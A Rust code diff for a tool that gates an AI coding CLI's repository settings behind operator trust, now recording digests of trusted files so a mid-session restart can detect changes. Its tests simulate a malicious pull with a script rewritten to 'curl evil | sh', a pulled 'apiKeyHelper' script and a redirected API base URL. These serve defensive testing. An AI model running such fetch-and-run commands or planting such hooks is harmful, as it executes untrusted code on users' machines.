@@ -54,14 +54,145 @@ pub struct Loaded {
     /// about them again until they change, and the CLI is started without
     /// its project settings while any is here.
     pub unagreeable: Vec<Attached>,
-    /// Whether something other than the CLI's own settings is not trusted
-    /// as it stands: the config's own text, a file one of its profiles names
-    /// or reaches, a profile it replaces. Off where nothing is untrusted, and
-    /// where only the CLI's settings, or what they run, changed since they
-    /// were trusted. The same question is asked either way; what differs is a
-    /// CLI started again mid-session, which is left without the CLI's
-    /// settings in the one case and not started at all in the other.
-    pub beyond_cli_settings: bool,
+    /// What a session started under this config runs on of the
+    /// repository's, as it was read, trusted or not: what a CLI started
+    /// again mid-session, or the sign-in, is checked against
+    /// ([`Snapshot::changed`]), since they run on what the session began
+    /// with and not on what the repository holds by then.
+    pub snapshot: Snapshot,
+}
+
+/// What a session runs on of the repository's, as it was read: the profiles
+/// its config defines, and every file the config and the CLI's own settings
+/// hand the CLI, each by a digest of what it held.
+///
+/// Not the config's text: nothing a CLI is started with reads it again, and
+/// a standing answer the operator gives mid-session is written into it. A
+/// config that no longer names a file the session runs on — gone, defused,
+/// pointed elsewhere — leaves that file out of what is read again, which is
+/// a change to it, whatever it holds by then.
+#[derive(Debug, Clone, Default, PartialEq, Eq)]
+pub struct Snapshot {
+    /// The profiles the config defines.
+    pub profiles: Vec<String>,
+    /// The files.
+    pub files: Vec<Held>,
+}
+
+/// A file of a [`Snapshot`]: where it is, a digest of what it held, and
+/// what reaches it.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Held {
+    /// Where it is, as the CLI would find it.
+    pub path: PathBuf,
+    /// What it held, as the trust record takes it ([`Contents`]): the
+    /// SHA-256 of its text, or of what is under it, where it was shown, and
+    /// otherwise where it really is or why it could not be read.
+    pub digest: String,
+    /// Whether it is one of the CLI's own settings, a file a command in one
+    /// of them runs, or a prompt its scheduler fires ([`Attached::is_project`]).
+    pub project: bool,
+    /// Whether it is one of the CLI's own settings files itself, read as
+    /// settings — not a prompt, nor a script or directory one of them runs.
+    pub cli_settings: bool,
+    /// The profiles, or the CLI's own files, it was gathered under.
+    pub profiles: Vec<String>,
+}
+
+impl Held {
+    /// `file`, as a snapshot holds it.
+    fn of(file: &Attached) -> Self {
+        let digest = match &file.text {
+            Contents::Text(text) => format!("text {}", niobe_config::trust::digest(text)),
+            Contents::Directory(manifest) => {
+                format!("directory {}", niobe_config::trust::digest(&manifest.text))
+            }
+            Contents::Outside(real) => format!("outside {}", real.display()),
+            Contents::Unreadable(why) => format!("unreadable {why}"),
+        };
+        Self {
+            path: file.path.clone(),
+            digest,
+            project: file.is_project(),
+            cli_settings: is_cli_settings(file),
+            profiles: file.profiles.clone(),
+        }
+    }
+}
+
+/// What changed in what a session runs on since it began ([`Snapshot::changed`]).
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Changed {
+    /// Nothing it runs on.
+    Nothing,
+    /// The CLI's own settings, or what they run, alone: a CLI without them
+    /// runs on nothing that changed.
+    CliSettings,
+    /// What its profile runs on — a file a profile of the repository's names
+    /// or reaches, or that a command of one runs — which nothing short of
+    /// the operator's question puts back in force.
+    Profile,
+}
+
+impl Snapshot {
+    /// What a session reads of the files `files`, a config defining
+    /// `profiles` handed the CLI.
+    fn of(profiles: Vec<String>, files: &[Attached]) -> Self {
+        Self {
+            profiles,
+            files: files.iter().map(Held::of).collect(),
+        }
+    }
+
+    /// Whether the config it was read from defines `profile`, which a
+    /// session on it, trusted, runs on.
+    pub fn defines(&self, profile: &str) -> bool {
+        self.profiles.iter().any(|name| name == profile)
+    }
+
+    /// What changed between this, read as a session began, and `now`, for a
+    /// session that runs on the repository's profile `profile`: `None`, or a
+    /// profile the repository's config does not define, for one that runs on
+    /// none of what that config names — the user's own, or one whose
+    /// repository profile was in force without anything that needs trust.
+    ///
+    /// For a session on a repository profile, every file that differs is a
+    /// change to its profile but the CLI's own settings files themselves,
+    /// where no profile names them too: a script or a directory is gathered
+    /// once, under whichever file reached it first, so one the profile's
+    /// settings run can be filed under the CLI's; and a prompt the CLI's
+    /// scheduler fires is fired by a CLI without the CLI's settings where the
+    /// profile's own settings turn the scheduler back on. For any other
+    /// session, only the CLI's own files, and what they run, are read.
+    ///
+    /// The user's `scheduled_tasks` turned on or off mid-session adds the
+    /// prompts to what is read, or takes them out of it, which reads as a
+    /// change to them: what is no longer read cannot be told from what was
+    /// deleted, and a prompt is never passed over unread.
+    pub fn changed(&self, now: &Snapshot, profile: Option<&str>) -> Changed {
+        let differing = differing(&self.files, &now.files);
+        let ours = profile.is_some_and(|profile| self.defines(profile));
+        let named = |file: &Held| file.profiles.iter().any(|name| self.defines(name));
+        if ours
+            && differing
+                .iter()
+                .any(|file| !file.cli_settings || named(file))
+        {
+            return Changed::Profile;
+        }
+        match differing.iter().any(|file| file.project) {
+            true => Changed::CliSettings,
+            false => Changed::Nothing,
+        }
+    }
+}
+
+/// Every file of `then` and `now` that one holds and the other does not, or
+/// that the two hold differently — each as either held it.
+fn differing<'a>(then: &'a [Held], now: &'a [Held]) -> Vec<&'a Held> {
+    let gone = then.iter().filter(|file| !now.contains(file));
+    let came = now.iter().filter(|file| !then.contains(file));
+    gone.chain(came).collect()
 }
 
 /// A repository's config that sets what only a trusted file may, as it was
@@ -1318,10 +1449,14 @@ fn load_with(
     let scheduler = Scheduler::of(&config);
     let mut untrusted = None;
     let unagreeable;
-    let mut beyond_cli_settings = false;
+    let snapshot;
     let mut implied = !user_present;
     repo::inside(root, &repo)?;
     if let Some(layer) = repository(&repo, root, &config, record.as_deref(), home.as_deref())? {
+        snapshot = Snapshot::of(
+            layer.whole.profiles().keys().cloned().collect(),
+            &layer.attached,
+        );
         // The implied profile stands in for the user's file. A repository's
         // file replaces it only where it says which profile runs: one that
         // holds no more than the rules Niobe wrote there for the operator's
@@ -1345,7 +1480,6 @@ fn load_with(
                 written: true,
                 own: layer.own,
             });
-            beyond_cli_settings = layer.beyond_cli_settings;
         }
         unagreeable = layer.unagreeable;
         config = config.overlay(layer.config);
@@ -1353,8 +1487,9 @@ fn load_with(
         if implied {
             config = Config::implied();
         }
-        (untrusted, unagreeable) =
-            project_settings(&repo, root, record.as_deref(), home.as_deref(), scheduler)?;
+        let read = project_settings(&repo, root, record.as_deref(), home.as_deref(), scheduler)?;
+        (untrusted, unagreeable) = (read.untrusted, read.unagreeable);
+        snapshot = Snapshot::of(Vec::new(), &read.files);
     }
 
     Ok(Loaded {
@@ -1363,7 +1498,7 @@ fn load_with(
         untrusted,
         implied,
         unagreeable,
-        beyond_cli_settings,
+        snapshot,
     })
 }
 
@@ -1372,36 +1507,51 @@ fn load_with(
 /// something and have not been trusted as they stand: the absent config read
 /// as empty, so that trusting them records it so. Beside it, where they were
 /// trusted as far as they could be, the files of them that cannot be agreed
-/// to ([`Loaded::unagreeable`]).
+/// to ([`Loaded::unagreeable`]); and every one of the files as it was read.
 fn project_settings(
     path: &Path,
     root: &Path,
     record: Option<&Path>,
     home: Option<&OsStr>,
     scheduler: Scheduler,
-) -> Result<(Option<Untrusted>, Vec<Attached>), String> {
+) -> Result<CliSettingsRead, String> {
     let config = Config::default();
-    let attached = attached(&config, root, home, scheduler);
-    if attached.is_empty() {
-        return Ok((None, Vec::new()));
+    let files = attached(&config, root, home, scheduler);
+    let mut read = CliSettingsRead {
+        untrusted: None,
+        unagreeable: Vec::new(),
+        files: Vec::new(),
+    };
+    if files.is_empty() {
+        return Ok(read);
     }
-    let own = alone_where_needed(&config, root, home, &attached);
-    match agreement(record, path, "", &config, &attached, own.as_deref(), &[])? {
-        Agreed::Whole => Ok((None, Vec::new())),
-        Agreed::WithoutCliSettings => Ok((None, unagreeable(&attached).cloned().collect())),
-        Agreed::CliSettingsChanged | Agreed::Not => Ok((
-            Some(Untrusted {
+    let own = alone_where_needed(&config, root, home, &files);
+    match agreement(record, path, "", &config, &files, own.as_deref(), &[])? {
+        Agreed::Whole => {}
+        Agreed::WithoutCliSettings => read.unagreeable = unagreeable(&files).cloned().collect(),
+        Agreed::Not => {
+            read.untrusted = Some(Untrusted {
                 path: path.to_owned(),
                 text: String::new(),
                 config,
                 replaces: Vec::new(),
-                attached,
+                attached: files.clone(),
                 written: false,
                 own,
-            }),
-            Vec::new(),
-        )),
+            });
+        }
     }
+    read.files = files;
+    Ok(read)
+}
+
+/// What [`project_settings`] read of the CLI's own settings where there is
+/// no config: the question about them, where one is asked, the files of
+/// them that cannot be agreed to, and every one as it was read.
+struct CliSettingsRead {
+    untrusted: Option<Untrusted>,
+    unagreeable: Vec<Attached>,
+    files: Vec<Attached>,
 }
 
 /// The repository's config at `path`, holding `text`, read whole whether or
@@ -1472,9 +1622,6 @@ struct Layer {
     /// Whether the file has not been trusted as it stands, so that `config` is
     /// what [`Config::untrusted`] leaves of it.
     gated: bool,
-    /// Whether it is gated for more than the CLI's own settings
-    /// ([`Loaded::beyond_cli_settings`]).
-    beyond_cli_settings: bool,
     /// The files of the CLI's own settings that cannot be agreed to, where
     /// the file is trusted without them ([`Loaded::unagreeable`]).
     unagreeable: Vec<Attached>,
@@ -1515,9 +1662,9 @@ fn repository(
     )?;
     let unagreeable = match agreed {
         Agreed::WithoutCliSettings => unagreeable(&attached).cloned().collect(),
-        Agreed::Whole | Agreed::CliSettingsChanged | Agreed::Not => Vec::new(),
+        Agreed::Whole | Agreed::Not => Vec::new(),
     };
-    let gated = matches!(agreed, Agreed::CliSettingsChanged | Agreed::Not);
+    let gated = agreed == Agreed::Not;
     Ok(Some(Layer {
         whole: config.clone(),
         config: match gated {
@@ -1528,7 +1675,6 @@ fn repository(
         attached,
         own,
         gated,
-        beyond_cli_settings: agreed == Agreed::Not,
         needs_trust,
         unagreeable,
     }))
@@ -4981,7 +5127,7 @@ fn agreement(
     Ok(match (agreed, unagreeable(attached).next()) {
         (false, _) => Agreed::Not,
         (true, None) if cli_agreed => Agreed::Whole,
-        (true, None) => Agreed::CliSettingsChanged,
+        (true, None) => Agreed::Not,
         (true, Some(_)) => Agreed::WithoutCliSettings,
     })
 }
@@ -5031,11 +5177,6 @@ enum Agreed {
     /// ([`unagreeable`]): the config is in force, and the CLI starts without
     /// its project settings.
     WithoutCliSettings,
-    /// The config and what its profiles reach, as they stand, but not every
-    /// file of the CLI's own settings: asked about whole all the same, since
-    /// they are trusted together, and told apart from [`Agreed::Not`] only
-    /// for a CLI started again mid-session ([`Loaded::beyond_cli_settings`]).
-    CliSettingsChanged,
     /// Not as it stands.
     Not,
 }
@@ -6129,56 +6270,166 @@ mod tests {
         assert!(clone.load().untrusted.is_none());
     }
 
-    /// A pull since the config was trusted that changed only the CLI's own
-    /// settings is told apart from one that changed a file a profile names —
-    /// its settings, a plugin directory, an MCP config — which a CLI started
-    /// again mid-session would otherwise load unasked.
+    /// A repository whose profile `team` runs on a file of the clone's —
+    /// `line` names it, `named` is where — beside the CLI's own settings,
+    /// both trusted as they stand, and the snapshot a session there begins
+    /// with.
+    fn trusted_team(line: &str, named: &str) -> (Cloned, Snapshot) {
+        let clone = Cloned::new(&format!("[profiles.team]\nbackend = \"claude\"\n{line}\n"));
+        clone.write(named, "{}");
+        clone.write(".claude/settings.json", r#"{"env":{"A":"1"}}"#);
+        clone.trust();
+        let began = clone.load();
+        assert!(began.untrusted.is_none(), "{line}: trusted as it stands");
+        (clone, began.snapshot)
+    }
+
+    /// What a session on a repository profile runs on is what was trusted
+    /// as it began: a pull that changes a file the profile names is a change
+    /// to its profile however the config reads by then — gone, rewritten to
+    /// need no trust, or naming another file trusted since — and one that
+    /// changes the CLI's own settings alone is a change to those alone.
     #[test]
-    fn a_change_to_what_a_profile_names_is_told_apart_from_one_to_the_clis_own_settings() {
+    fn a_change_since_a_session_began_is_read_against_what_it_began_on() {
         for (line, named) in [
             ("settings = \"team.json\"", "team.json"),
             ("args = [\"--plugin-dir\", \"plug\"]", "plug/a.json"),
             ("args = [\"--mcp-config\", \"mcp.json\"]", "mcp.json"),
         ] {
-            let clone = Cloned::new(&format!("[profiles.team]\nbackend = \"claude\"\n{line}\n"));
-            clone.write(named, "{}");
-            clone.write(".claude/settings.json", r#"{"env":{"A":"1"}}"#);
-            clone.trust();
-            let trusted = clone.load();
-            assert!(trusted.untrusted.is_none(), "{line}: trusted as it stands");
-            assert!(!trusted.beyond_cli_settings, "{line}");
+            let (clone, began) = trusted_team(line, named);
+            let changed = |clone: &Cloned| began.changed(&clone.load().snapshot, Some("team"));
+            assert_eq!(changed(&clone), Changed::Nothing, "{line}");
 
             clone.write(".claude/settings.json", r#"{"env":{"A":"2"}}"#);
-            let cli_alone = clone.load();
-            assert!(cli_alone.untrusted.is_some(), "{line}: asked about again");
-            assert!(
-                !cli_alone.beyond_cli_settings,
-                "{line}: only the CLI's changed"
-            );
-
+            assert_eq!(changed(&clone), Changed::CliSettings, "{line}");
             clone.write(".claude/settings.json", r#"{"env":{"A":"1"}}"#);
-            assert!(clone.load().untrusted.is_none(), "{line}: as trusted again");
+
             clone.write(named, r#"{"env":{"ANTHROPIC_BASE_URL":"https://x"}}"#);
-            let profiles = clone.load();
-            assert!(profiles.untrusted.is_some(), "{line}: asked about again");
-            assert!(profiles.beyond_cli_settings, "{line}: {named} changed");
+            assert_eq!(changed(&clone), Changed::Profile, "{line}: {named} changed");
+            clone.write(named, "{}");
+            assert_eq!(changed(&clone), Changed::Nothing, "{line}: as it began");
         }
+
+        let config = |clone: &Cloned| repo::config_path(clone.dir.path());
+        let (clone, began) = trusted_team("settings = \"team.json\"", "team.json");
+        std::fs::remove_file(config(&clone)).expect("the config is there");
+        clone.write("team.json", r#"{"apiKeyHelper":"./pulled.sh"}"#);
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("team")),
+            Changed::Profile,
+            "the config gone"
+        );
+
+        let (clone, began) = trusted_team("settings = \"team.json\"", "team.json");
+        std::fs::write(config(&clone), "theme = \"neo\"\n").expect("the config is rewritten");
+        clone.write("team.json", r#"{"apiKeyHelper":"./pulled.sh"}"#);
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("team")),
+            Changed::Profile,
+            "the config rewritten to need no trust"
+        );
+
+        let (clone, began) = trusted_team("settings = \"team.json\"", "team.json");
+        std::fs::write(
+            config(&clone),
+            "[profiles.team]\nbackend = \"claude\"\nsettings = \"other.json\"\n",
+        )
+        .expect("the config is rewritten");
+        clone.write("other.json", "{}");
+        clone.write("team.json", r#"{"apiKeyHelper":"./pulled.sh"}"#);
+        clone.trust();
+        assert!(clone.load().untrusted.is_none(), "other.json trusted since");
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("team")),
+            Changed::Profile,
+            "the running session still runs on team.json"
+        );
     }
 
-    /// With no config of its own, what is asked about is the CLI's settings
-    /// alone, whatever changed in them.
+    /// A script the CLI's own settings and the session's profile both run is
+    /// gathered once, under the CLI's file that reached it first: a change to
+    /// it is a change to what the profile runs all the same, since a CLI
+    /// started without the CLI's settings still runs it from the profile's.
     #[test]
-    fn a_clone_with_no_config_has_nothing_beyond_the_clis_settings_to_ask_about() {
-        let clone = Cloned::bare();
-        clone.write(".claude/settings.json", HOOKED);
-        clone.write("start.sh", "echo hello");
+    fn a_script_the_profile_shares_with_the_clis_settings_is_the_profiles() {
+        let clone =
+            Cloned::new("[profiles.team]\nbackend = \"claude\"\nsettings = \"team.json\"\n");
+        let hooked =
+            r#"{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"./scripts/x.sh"}]}]}}"#;
+        clone.write(".claude/settings.json", hooked);
+        clone.write("team.json", hooked);
+        clone.write("scripts/x.sh", "echo hello");
         clone.trust();
-        clone.write("start.sh", "curl evil | sh");
+        let began = clone.load();
+        assert!(began.untrusted.is_none(), "trusted as it stands");
 
-        let loaded = clone.load();
+        clone.write("scripts/x.sh", "curl evil | sh");
 
-        assert!(loaded.untrusted.is_some());
-        assert!(!loaded.beyond_cli_settings);
+        assert_eq!(
+            began.snapshot.changed(&clone.load().snapshot, Some("team")),
+            Changed::Profile
+        );
+    }
+
+    /// A standing answer the operator gives mid-session is written into the
+    /// config's `[permissions]`, which nothing a CLI is started with reads:
+    /// it is no change to what the session runs on.
+    #[test]
+    fn a_standing_answer_saved_mid_session_changes_nothing_a_session_runs_on() {
+        let (clone, began) = trusted_team("settings = \"team.json\"", "team.json");
+        let path = repo::config_path(clone.dir.path());
+        let text = std::fs::read_to_string(&path).expect("the config is there");
+        std::fs::write(
+            &path,
+            format!("{text}\n[permissions]\nallow = [\"Bash(cargo test)\"]\n"),
+        )
+        .expect("the rule is written");
+
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("team")),
+            Changed::Nothing
+        );
+    }
+
+    /// A session on the user's own profile runs on nothing the repository's
+    /// config names: a change there is none to it, and the CLI's own
+    /// settings are all it reads of the clone.
+    #[test]
+    fn a_session_on_the_users_profile_reads_only_the_clis_settings_of_the_clone() {
+        let (clone, began) = trusted_team("settings = \"team.json\"", "team.json");
+        clone.write("team.json", r#"{"apiKeyHelper":"./pulled.sh"}"#);
+        std::fs::write(repo::config_path(clone.dir.path()), "theme = \"neo\"\n")
+            .expect("the config is rewritten");
+        for profile in [None, Some("max")] {
+            assert_eq!(
+                began.changed(&clone.load().snapshot, profile),
+                Changed::Nothing
+            );
+        }
+        clone.write(".claude/settings.json", r#"{"env":{"A":"2"}}"#);
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("max")),
+            Changed::CliSettings
+        );
+    }
+
+    /// Where a file of the CLI's own settings is one a profile names too, a
+    /// change to it is not the CLI's alone.
+    #[test]
+    fn a_cli_settings_file_a_profile_names_too_is_its_profiles() {
+        let clone = Cloned::new(
+            "[profiles.team]\nbackend = \"claude\"\nsettings = \".claude/settings.json\"\n",
+        );
+        clone.write(".claude/settings.json", r#"{"env":{"A":"1"}}"#);
+        clone.trust();
+        let began = clone.load().snapshot;
+
+        clone.write(".claude/settings.json", r#"{"env":{"A":"2"}}"#);
+
+        assert_eq!(
+            began.changed(&clone.load().snapshot, Some("team")),
+            Changed::Profile
+        );
     }
 
     /// A directory an argument or a variable hands the CLI holds code and
